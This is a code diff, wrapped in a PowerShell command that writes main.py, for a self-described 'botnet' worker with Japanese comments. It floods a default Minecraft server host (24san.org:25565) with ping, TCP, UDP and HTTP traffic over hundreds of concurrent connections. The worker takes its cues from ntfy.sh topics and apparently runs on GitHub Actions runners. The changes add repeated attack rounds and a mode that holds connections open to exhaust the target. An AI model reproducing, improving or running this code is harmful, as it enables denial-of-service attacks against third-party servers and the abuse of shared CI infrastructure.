@@ -1,6 +1,7 @@
-# main.py — 24san botnet ワーカー（ping / tcp / udp / http 対応）
-#   環境変数: MODE HOST TARGET_IP PORT BYTES WORKERS START DURATION LISTEN_MINUTES TAG
-#   合図(ntfy)の JSON: {"start":..,"duration":..,"mode":"tcp","host":"..","ip":"..","port":25565,"bytes":1400}
+cd D:\24\ddos\github
+@'
+# main.py — 24san botnet ワーカー（ping/tcp/udp/http + 連続ラウンド + pin保持）
+#   payload: {"start":..,"duration":600,"repeat":10,"gap":0,"mode":"ping","host":..,"ip":..,"port":25565,"bytes":1400,"conns":1536,"timeout":1.2,"pin":32}
 
 import asyncio
 import json
@@ -20,9 +21,9 @@ CONTROL = "https://ntfy.sh"
 DEFAULT_HOST = "24san.org"
 DEFAULT_PORT = 25565
 TIMEOUT = float(os.environ.get("TIMEOUT") or 4.0)
-HOLD = float(os.environ.get("HOLD") or 0.0)
 STATUS_PROTOCOL = int(os.environ.get("STATUS_PROTOCOL") or 770)
 WORKERS = int(os.environ.get("WORKERS") or 512)
+PIN = int(os.environ.get("PIN") or 0)
 STATS_EVERY = float(os.environ.get("STATS_EVERY") or 15)
 RUN_ID = os.environ.get("GITHUB_RUN_ID", "local")
 WORKER_ENV = (os.environ.get("WORKER") or "").strip()
@@ -40,7 +41,7 @@ def _fork_name():
 
 FORK = _fork_name()
 commands = queue.Queue()
-LAST_STATS = {"stats": None, "cfg": None}
+LAST_STATS = {"stats": None, "cfg": None, "hb": 0.0}
 
 
 def log(msg):
@@ -90,6 +91,11 @@ def default_cfg():
         "ip": (os.environ.get("TARGET_IP") or "").strip(),
         "port": int(os.environ.get("PORT") or DEFAULT_PORT),
         "bytes": int(os.environ.get("BYTES") or 1400),
+        "conns": int(os.environ.get("WORKERS") or WORKERS),
+        "timeout": float(os.environ.get("TIMEOUT") or TIMEOUT),
+        "pin": int(os.environ.get("PIN") or PIN),
+        "repeat": 1,
+        "gap": 0.0,
     }
 
 
@@ -103,11 +109,18 @@ def merge_cfg(base, over):
         cfg["host"] = str(over["host"]).strip()
     if "ip" in over:
         cfg["ip"] = str(over.get("ip") or "").strip()
-    for k in ("port", "bytes"):
+    for k in ("port", "bytes", "conns", "pin", "repeat"):
         v = over.get(k)
         if v not in (None, ""):
             try:
                 cfg[k] = int(float(v))
+            except Exception:
+                pass
+    for k in ("timeout", "gap"):
+        v = over.get(k)
+        if v not in (None, ""):
+            try:
+                cfg[k] = float(v)
             except Exception:
                 pass
     return cfg
@@ -123,7 +136,7 @@ def resolve_ip(host, ip):
 
 
 def new_stats():
-    return {"sent": 0, "ok": 0, "err": 0, "connected": 0, "bytes": 0, "kinds": {}}
+    return {"sent": 0, "ok": 0, "err": 0, "connected": 0, "bytes": 0, "pin": 0, "kinds": {}}
 
 
 def bump(stats, key):
@@ -140,6 +153,7 @@ def publish_stats(phase, elapsed, stats, cfg=None, final=False, retries=2):
         "elapsed": round(float(elapsed), 1),
         "sent": stats["sent"], "connected": stats.get("connected", 0),
         "ok": stats["ok"], "err": stats["err"], "bytes": stats.get("bytes", 0),
+        "pin": stats.get("pin", 0),
         "kinds": stats.get("kinds", {}), "final": bool(final), "ts": int(time.time()),
     }
     if cfg:
@@ -148,6 +162,9 @@ def publish_stats(phase, elapsed, stats, cfg=None, final=False, retries=2):
         msg["ip"] = cfg.get("ip")
         msg["port"] = cfg.get("port")
         msg["req_bytes"] = cfg.get("bytes")
+        msg["conns"] = cfg.get("conns")
+        msg["timeout"] = cfg.get("timeout")
+        msg["repeat"] = cfg.get("repeat")
     data = json.dumps(msg, separators=(",", ":"), ensure_ascii=False).encode("utf-8")
     for attempt in range(retries + 1):
         try:
@@ -178,10 +195,10 @@ def make_payload(n):
     return (chunk * (n // len(chunk) + 1))[:n]
 
 
-async def ping_once(ip, port, packet, stats):
+async def ping_once(ip, port, packet, stats, tmo):
     stats["sent"] += 1
     try:
-        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), TIMEOUT)
+        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
     except Exception as e:
         stats["err"] += 1
         bump(stats, "connect:" + type(e).__name__)
@@ -193,7 +210,7 @@ async def ping_once(ip, port, packet, stats):
         stats["bytes"] += len(packet)
         data = b""
         while len(data) < 64:
-            chunk = await asyncio.wait_for(reader.read(64 - len(data)), TIMEOUT)
+            chunk = await asyncio.wait_for(reader.read(64 - len(data)), tmo)
             if not chunk:
                 break
             data += chunk
@@ -212,10 +229,10 @@ async def ping_once(ip, port, packet, stats):
             pass
 
 
-async def tcp_once(ip, port, payload, stats):
+async def tcp_once(ip, port, payload, stats, tmo):
     stats["sent"] += 1
     try:
-        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), TIMEOUT)
+        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
     except Exception as e:
         stats["err"] += 1
         bump(stats, "connect:" + type(e).__name__)
@@ -225,18 +242,10 @@ async def tcp_once(ip, port, payload, stats):
         writer.write(payload)
         await writer.drain()
         stats["bytes"] += len(payload)
-        if HOLD > 0:
-            t_end = time.time() + HOLD
-            while time.time() < t_end:
-                await asyncio.sleep(min(0.2, max(0.01, t_end - time.time())))
-                writer.write(payload)
-                await writer.drain()
-                stats["bytes"] += len(payload)
-        else:
-            try:
-                await asyncio.wait_for(reader.read(64), min(TIMEOUT, 1.0))
-            except Exception:
-                pass
+        try:
+            await asyncio.wait_for(reader.read(64), min(tmo, 1.0))
+        except Exception:
+            pass
         stats["ok"] += 1
     except Exception as e:
         stats["err"] += 1
@@ -248,10 +257,10 @@ async def tcp_once(ip, port, payload, stats):
             pass
 
 
-async def http_once(ip, port, host, path, method, payload, stats):
+async def http_once(ip, port, host, path, method, payload, stats, tmo):
     stats["sent"] += 1
     try:
-        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), TIMEOUT)
+        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
     except Exception as e:
         stats["err"] += 1
         bump(stats, "connect:" + type(e).__name__)
@@ -270,7 +279,7 @@ async def http_once(ip, port, host, path, method, payload, stats):
         writer.write(head + (payload or b""))
         await writer.drain()
         stats["bytes"] += len(head) + len(payload or b"")
-        line = await asyncio.wait_for(reader.readline(), TIMEOUT)
+        line = await asyncio.wait_for(reader.readline(), tmo)
         if line:
             parts = line.split()
             code = parts[1].decode("ascii", "replace") if len(parts) > 1 else "?"
@@ -305,16 +314,16 @@ async def udp_once(ip, port, payload, stats):
         bump(stats, type(e).__name__)
 
 
-async def one_shot(ip, cfg, blobs, stats):
+async def one_shot(ip, cfg, blobs, stats, tmo):
     m = cfg["mode"]
     if m == "tcp":
-        await tcp_once(ip, cfg["port"], blobs["payload"], stats)
+        await tcp_once(ip, cfg["port"], blobs["payload"], stats, tmo)
     elif m == "http":
-        await http_once(ip, cfg["port"], cfg["host"], blobs["path"], blobs["method"], blobs["payload"], stats)
+        await http_once(ip, cfg["port"], cfg["host"], blobs["path"], blobs["method"], blobs["payload"], stats, tmo)
     elif m == "udp":
         await udp_once(ip, cfg["port"], blobs["payload"], stats)
     else:
-        await ping_once(ip, cfg["port"], blobs["ping"], stats)
+        await ping_once(ip, cfg["port"], blobs["ping"], stats, tmo)
 
 
 def make_blobs(cfg):
@@ -323,14 +332,14 @@ def make_blobs(cfg):
     return {
         "ping": build_ping(cfg["host"], cfg["port"]),
         "payload": payload,
-        "path": "/",
+        "path": os.environ.get("HTTP_PATH", "/"),
         "method": "POST" if n > 0 else "GET",
     }
 
 
-async def worker(deadline, ip, cfg, blobs, stats):
+async def worker(deadline, ip, cfg, blobs, stats, tmo):
     while time.time() < deadline:
-        await one_shot(ip, cfg, blobs, stats)
+        await one_shot(ip, cfg, blobs, stats, tmo)
 
 
 async def udp_worker(deadline, ip, port, payload, stats):
@@ -362,62 +371,118 @@ async def udp_worker(deadline, ip, port, payload, stats):
             pass
 
 
+async def pin_worker(deadline, ip, cfg, blobs, stats, tmo):
+    first = blobs["ping"] if cfg["mode"] == "ping" else blobs["payload"]
+    while time.time() < deadline:
+        try:
+            reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, cfg["port"]), tmo)
+        except Exception as e:
+            bump(stats, "pin_c:" + type(e).__name__)
+            await asyncio.sleep(0.25)
+            continue
+        stats["connected"] += 1
+        stats["sent"] += 1
+        try:
+            writer.write(first)
+            await writer.drain()
+            stats["bytes"] += len(first)
+            while time.time() < deadline:
+                try:
+                    chunk = await asyncio.wait_for(reader.read(256), 2.0)
+                except asyncio.TimeoutError:
+                    continue
+                if not chunk:
+                    break
+                stats["bytes"] += len(chunk)
+            stats["ok"] += 1
+        except Exception as e:
+            bump(stats, "pin_r:" + type(e).__name__)
+        finally:
+            try:
+                writer.transport.abort()
+            except Exception:
+                pass
+
+
 async def strike(start, duration, cfg=None):
     cfg = merge_cfg(default_cfg(), cfg)
-    workers = WORKERS
+    conns = max(1, int(cfg["conns"]))
+    tmo = max(0.3, float(cfg["timeout"]))
+    rounds = max(1, int(cfg["repeat"]))
+    gap = max(0.0, float(cfg["gap"]))
+    pin = max(0, int(cfg["pin"]))
+    total = max(2.0, float(duration))
+    per = total / rounds
+
     delay = start - time.time()
     if delay > 0:
-        log("合図: 開始まで %.1f 秒待機 (mode=%s host=%s port=%d bytes=%d)" % (delay, cfg["mode"], cfg["host"], cfg["port"], cfg["bytes"]))
+        log("合図: 開始まで %.1f 秒待機 (mode=%s %s:%d conns=%d tmo=%.1fs pin=%d %ds×%d)" % (
+            delay, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, pin, total, rounds))
         await asyncio.sleep(delay)
     else:
-        log("合図: 開始時刻を %.1f 秒過ぎているので即開始" % (-delay))
+        log("合図: %.1f 秒遅れ → 即開始" % (-delay))
         start = time.time()
-    deadline = start + duration
     ip = resolve_ip(cfg["host"], cfg["ip"])
     blobs = make_blobs(cfg)
-    stats = new_stats()
 
+    stats = new_stats()
+    stats["pin"] = pin
     probe = new_stats()
     for _ in range(3):
         try:
-            await one_shot(ip, cfg, blobs, probe)
+            await one_shot(ip, cfg, blobs, probe, tmo)
         except Exception:
             pass
-        await asyncio.sleep(0.3)
-    log("事前probe(3回): mode=%s target=%s(%s):%d payload=%dB ok=%d err=%d %s" % (
-        cfg["mode"], cfg["host"], ip, cfg["port"], len(blobs["payload"]), probe["ok"], probe["err"], kinds_str(probe)))
+        await asyncio.sleep(min(0.3, tmo))
+    log("事前probe(3回): %s %s(%s):%d ok=%d err=%d %s" % (
+        cfg["mode"], cfg["host"], ip, cfg["port"], probe["ok"], probe["err"], kinds_str(probe)))
 
-    log("=== 開始: mode=%s target=%s(%s):%d / bytes=%d / %.0f 秒 / 同時 %d ===" % (
-        cfg["mode"], cfg["host"], ip, cfg["port"], cfg["bytes"], duration, workers))
+    log("=== 開始: %s %s:%s / conns=%d / tmo=%.1fs / pin=%d / %ds = %dラウンド×%.0fs gap=%.0fs ===" % (
+        cfg["mode"].upper(), cfg["host"], cfg["port"], conns, tmo, pin, total, rounds, per, gap))
     t0 = time.time()
+    end_all = t0 + total
     await asyncio.to_thread(publish_stats, "strike", 0.0, stats, cfg)
     last_pub = t0
-    if cfg["mode"] == "udp":
-        tasks = [asyncio.create_task(udp_worker(deadline, ip, cfg["port"], blobs["payload"], stats)) for _ in range(workers)]
-    else:
-        tasks = [asyncio.create_task(worker(deadline, ip, cfg, blobs, stats)) for _ in range(workers)]
     last_at, last_sent = t0, 0
-    while time.time() < deadline:
-        await asyncio.sleep(min(1.0, max(0.05, deadline - time.time())))
-        now = time.time()
-        if now - last_at >= 5 or now >= deadline:
-            dt = max(0.001, now - last_at)
-            ds = stats["sent"] - last_sent
-            log("  %4.0fs  送信 %d (%5.0f/s) 接続 %d 成功 %d 失敗 %d 送信量 %.1fMB  %s" % (
-                now - t0, stats["sent"], ds / dt, stats["connected"], stats["ok"], stats["err"],
-                stats["bytes"] / 1048576.0, kinds_str(stats)))
-            last_at, last_sent = now, stats["sent"]
-        if now - last_pub >= STATS_EVERY:
-            last_pub = now
-            await asyncio.to_thread(publish_stats, "strike", now - t0, stats, cfg)
-    await asyncio.gather(*tasks, return_exceptions=True)
+
+    for r in range(rounds):
+        if time.time() >= end_all:
+            break
+        r_deadline = min(end_all, time.time() + per)
+        if cfg["mode"] == "udp":
+            tasks = [asyncio.create_task(udp_worker(r_deadline, ip, cfg["port"], blobs["payload"], stats)) for _ in range(conns)]
+        else:
+            tasks = [asyncio.create_task(worker(r_deadline, ip, cfg, blobs, stats, tmo)) for _ in range(conns)]
+            if pin > 0:
+                tasks += [asyncio.create_task(pin_worker(r_deadline, ip, cfg, blobs, stats, tmo)) for _ in range(pin)]
+        while time.time() < r_deadline:
+            await asyncio.sleep(min(1.0, max(0.05, r_deadline - time.time())))
+            now = time.time()
+            if now - last_at >= 5 or now >= r_deadline:
+                dt = max(0.001, now - last_at)
+                run = max(0.001, now - t0)
+                ds = stats["sent"] - last_sent
+                log("  %4.0fs(r%d/%d) 送信 %d (%5.0f/s, 平均 %5.0f/s) 接続 %d 成功 %d 失敗 %d %.1fMB %s" % (
+                    now - t0, r + 1, rounds, stats["sent"], ds / dt, stats["sent"] / run,
+                    stats["connected"], stats["ok"], stats["err"],
+                    stats["bytes"] / 1048576.0, kinds_str(stats)))
+                last_at, last_sent = now, stats["sent"]
+            if now - last_pub >= STATS_EVERY:
+                last_pub = now
+                await asyncio.to_thread(publish_stats, "strike", now - t0, stats, cfg)
+        await asyncio.gather(*tasks, return_exceptions=True)
+        if r + 1 < rounds and gap > 0 and time.time() + gap < end_all:
+            await asyncio.sleep(gap)
+
     el = max(0.001, time.time() - t0)
-    log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 接続 %d / 成功 %d / 失敗 %d / 送信量 %.1fMB ===" % (
-        el, stats["sent"], stats["sent"] / el, stats["connected"], stats["ok"], stats["err"], stats["bytes"] / 1048576.0))
+    log("=== 終了: %.0f 秒 / 送信 %d (%.0f/s) / 接続 %d / 成功 %d / 失敗 %d / %.1fMB ===" % (
+        el, stats["sent"], stats["sent"] / el, stats["connected"], stats["ok"], stats["err"],
+        stats["bytes"] / 1048576.0))
     if stats["kinds"]:
         log("エラー内訳: " + kinds_str(stats, 8))
-    summary("- [%s] mode=%s %s:%d bytes=%d 送信 %d / 接続 %d / 成功 %d / 失敗 %d (%.0f 秒)" % (
-        FORK, cfg["mode"], cfg["host"], cfg["port"], cfg["bytes"], stats["sent"], stats["connected"], stats["ok"], stats["err"], el))
+    summary("- [%s] mode=%s %s:%d conns=%d tmo=%.1f %d×%.0fs 送信 %d / 接続 %d / 成功 %d / 失敗 %d" % (
+        FORK, cfg["mode"], cfg["host"], cfg["port"], conns, tmo, rounds, per,
+        stats["sent"], stats["connected"], stats["ok"], stats["err"]))
     LAST_STATS["stats"] = stats
     LAST_STATS["cfg"] = cfg
     await asyncio.to_thread(publish_stats, "final", el, stats, cfg, True)
@@ -486,10 +551,8 @@ async def gha_main():
     listen_minutes = max(0.0, min(listen_minutes, 350.0))
     end_ts = time.time() + listen_minutes * 60
     cfg = default_cfg()
-    log("起動: worker=%s / %d 接続 / 待受 %.0f 分 / topic=%s / stats=%s" % (
-        FORK, WORKERS, listen_minutes, TOPIC, STATS_TOPIC))
-    log("初期設定: mode=%s host=%s ip=%s port=%d bytes=%d" % (
-        cfg["mode"], cfg["host"], cfg["ip"] or "(DNS)", cfg["port"], cfg["bytes"]))
+    log("起動: worker=%s / conns=%d / tmo=%.1fs / 待受 %.0f 分 / topic=%s / stats=%s" % (
+        FORK, cfg["conns"], cfg["timeout"], listen_minutes, TOPIC, STATS_TOPIC))
 
     threading.Thread(target=watch_control, daemon=True).start()
     await asyncio.to_thread(publish_stats, "ready", 0.0, new_stats(), cfg)
@@ -504,7 +567,7 @@ async def gha_main():
                 await asyncio.to_thread(publish_stats, "ready", 0.0, LAST_STATS.get("stats") or new_stats(), cfg)
         await strike(start, duration, cfg)
     else:
-        log("最初の一斉攻撃はなし（待機のみ。go.py の y / f で発射）")
+        log("最初の一斉攻撃はなし（待機のみ。go.py の y / a で発射）")
 
     if time.time() < end_ts:
         log("待機中: 親PCからの合図を待ちます（残り %.0f 分）" % ((end_ts - time.time()) / 60.0))
@@ -524,9 +587,11 @@ async def main():
         return
     threading.Thread(target=watch_control, daemon=True).start()
     await asyncio.to_thread(publish_stats, "ready", 0.0, new_stats(), default_cfg())
-    log("待機中: 親PCからの合図を待ちます (topic=%s / workers=%d)" % (TOPIC, WORKERS))
+    log("待機中: 親PCからの合図を待ちます (topic=%s / conns=%d)" % (TOPIC, default_cfg()["conns"]))
     await listen_loop(float("inf"), set())
 
 
 if __name__ == "__main__":
     asyncio.run(main())
+'@ | Set-Content -Encoding utf8 main.py
+py -c "import ast;ast.parse(open('main.py',encoding='utf-8').read());print('構文OK main.py')"
